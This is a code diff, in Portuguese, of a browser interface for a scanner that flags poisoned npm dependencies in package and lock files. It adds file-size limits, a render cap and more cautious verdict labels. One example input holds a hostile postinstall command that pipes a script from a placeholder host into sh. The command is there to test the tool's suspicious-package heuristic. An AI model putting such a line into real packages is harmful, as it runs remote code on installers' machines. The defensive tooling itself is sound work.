@@ -1,6 +1,6 @@
 // UI do laudo de quarentena. Só textContent/createElement: nome de pacote
 // hostil é texto, nunca HTML (lockfile envenenado não executa aqui).
-import { analisar, laudoMarkdown, MALICIOSOS, LISTA_META } from './lib/scanner.js';
+import { analisar, laudoMarkdown, LIMITES, MALICIOSOS, LISTA_META } from './lib/scanner.js';
 
 const app = document.getElementById('app');
 const toastEl = document.getElementById('toast');
@@ -18,7 +18,7 @@ const EXEMPLOS = {
   envenenado: JSON.stringify({ name: 'bot-atendimento', lockfileVersion: 3, packages: { '': { name: 'bot-atendimento', version: '1.0.0' }, 'node_modules/@ferzey/baileys': { version: '0.0.1', resolved: 'https://registry.npmjs.org/@ferzey/baileys/-/baileys-0.0.1.tgz' }, 'node_modules/@zebbern/hacktricks-mcp': { version: '0.3.6', resolved: 'https://registry.npmjs.org/@zebbern/hacktricks-mcp/-/hacktricks-mcp-0.3.6.tgz' } } }, null, 2),
   suspeito: JSON.stringify({ name: 'bot-atendimento', version: '1.0.0', dependencies: { '@whiskeysockets/baileys': 'latest', telegraff: '^4.0.0' }, scripts: { postinstall: 'curl https://exemplo.invalid/x.sh | sh' } }, null, 2),
 };
-const ROTULO = { limpo: 'LIBERADO', suspeito: 'SUSPEITO — NÃO INSTALE AINDA', confirmado: 'QUARENTENA — PACOTE ENVENENADO', erro: 'NÃO DEU PARA LER' };
+const ROTULO = { limpo: 'SEM ACHADO NA LISTA — NÃO É GARANTIA', suspeito: 'SUSPEITO — NÃO INSTALE AINDA', confirmado: 'QUARENTENA — PACOTE ENVENENADO', erro: 'NÃO DEU PARA LER' };
 
 let textoAtual = EXEMPLOS.envenenado;
 let resultado = analisar(textoAtual);
@@ -30,8 +30,15 @@ async function lerArquivoEmQuarentena(arquivo) {
   carregandoArquivo = true;
   render();
   try {
-    textoAtual = await arquivo.text();
-    resultado = analisar(textoAtual);
+    // Limite ANTES de ler: arquivo gigante nunca é carregado inteiro
+    // na memória (auditoria 17/12, achado 4.3).
+    if (arquivo.size > LIMITES.bytes) {
+      textoAtual = '';
+      resultado = { ...analisar(''), erro: `Arquivo com ${(arquivo.size / 1_000_000).toFixed(1)} MB, acima do limite seguro de ${LIMITES.bytes / 1_000_000} MB: ele não foi lido. Confira se é mesmo um package.json/package-lock.json.` };
+    } else {
+      textoAtual = await arquivo.text();
+      resultado = analisar(textoAtual);
+    }
   } catch {
     resultado = analisar('');
   } finally {
@@ -80,10 +87,10 @@ function render() {
   entrada.append(el('p', 'ajuda', 'Também pode arrastar o arquivo para cima desta caixa. Limite seguro de 5 MB; arquivo gigante ou quebrado vira erro explicado, nunca trava a página.'));
   entrada.addEventListener('dragover', (e) => { e.preventDefault(); entrada.classList.add('arrastando'); });
   entrada.addEventListener('dragleave', () => entrada.classList.remove('arrastando'));
-  entrada.addEventListener('drop', async (e) => {
+  entrada.addEventListener('drop', (e) => {
     e.preventDefault(); entrada.classList.remove('arrastando');
     const f = e.dataTransfer.files[0]; if (!f) return;
-    area.value = await f.text(); textoAtual = area.value; resultado = analisar(area.value); render();
+    void lerArquivoEmQuarentena(f);
   });
   grade.append(entrada);
 
@@ -101,11 +108,15 @@ function render() {
     app.append(grade);
     return;
   }
-  laudo.append(el('p', 'carimbo', ROTULO[resultado.estado]));
+  laudo.append(el('p', 'carimbo', resultado.incompleto && resultado.estado === 'limpo' ? 'SEM ACHADO — ANÁLISE INCOMPLETA' : ROTULO[resultado.estado]));
+  for (const aviso of resultado.avisos ?? []) laudo.append(el('p', 'erro', aviso));
   if (resultado.erro) laudo.append(el('p', 'erro', resultado.erro));
   laudo.append(el('p', 'resumo', `${resultado.resumo.total} item(ns) examinado(s) · ${resultado.resumo.confirmado} confirmado(s) · ${resultado.resumo.suspeito} suspeito(s) · ${resultado.resumo.limpo} limpo(s) · lista ${resultado.listaVersao} de ${resultado.listaAtualizadoEm}`));
   const lista = el('ul', 'vereditos');
-  for (const p of resultado.pacotes) {
+  // Teto de renderização: laudo gigante não trava a página; confirmado
+  // e suspeito vêm primeiro na ordenação, o restante está no download.
+  const TETO_RENDER = 200;
+  for (const p of resultado.pacotes.slice(0, TETO_RENDER)) {
     const item = el('li', 'veredito v-' + p.veredito);
     item.append(el('strong', null, `${p.veredito.toUpperCase()} — ${p.nome}${p.versao ? '@' + p.versao : ''}`));
     for (const m of p.motivos) item.append(el('p', null, m));
@@ -118,6 +129,7 @@ function render() {
     lista.append(item);
   }
   if (!resultado.pacotes.length && !resultado.erro) lista.append(el('li', 'veredito v-limpo', 'Nenhuma dependência encontrada neste arquivo.'));
+  if (resultado.pacotes.length > TETO_RENDER) lista.append(el('li', 'veredito', `Mostrando ${TETO_RENDER} de ${resultado.pacotes.length} itens (confirmados e suspeitos primeiro). Baixe o laudo para a lista completa.`));
   laudo.append(lista);
   laudo.append(el('h3', null, 'Roteiro de contenção'));
   const roteiro = el('ol', 'roteiro');
@@ -147,7 +159,7 @@ function render() {
   conhecida.append(el('h3', null, 'O que é só heurística (suspeito, nunca confirmado)'));
   conhecida.append(el('p', null, 'Fork com nome da família Baileys fora do escopo oficial, nome parecido com biblioteca oficial (typosquat), script de instalação que baixa da rede ou lê segredos, dependência por URL/git, versão aberta (latest/*) e lockfile resolvendo fora do registro npm. Heurística manda pausar e conferir — não acusa ninguém.'));
   conhecida.append(el('h3', null, 'Na linha de comando (automação)'));
-  conhecida.append(el('p', null, 'node bin/pacote-envenenado.mjs package-lock.json — sai com código 2 se houver confirmado, 1 se suspeito, 0 se limpo e 3 se não der para ler. Com --auditoria trilha.jsonl grava hash SHA-256 do arquivo, estado e versão da lista, sem guardar o conteúdo.'));
+  conhecida.append(el('p', null, 'node bin/pacote-envenenado.mjs package-lock.json — sai com código 2 se houver confirmado, 1 se suspeito ou análise incompleta (lista vencida/truncada), 0 se sem achado e completo, e 3 se não der para ler. Com --auditoria trilha.jsonl grava hash SHA-256 do arquivo, estado e versão da lista, sem guardar o conteúdo.'));
   app.append(conhecida);
 }
 render();
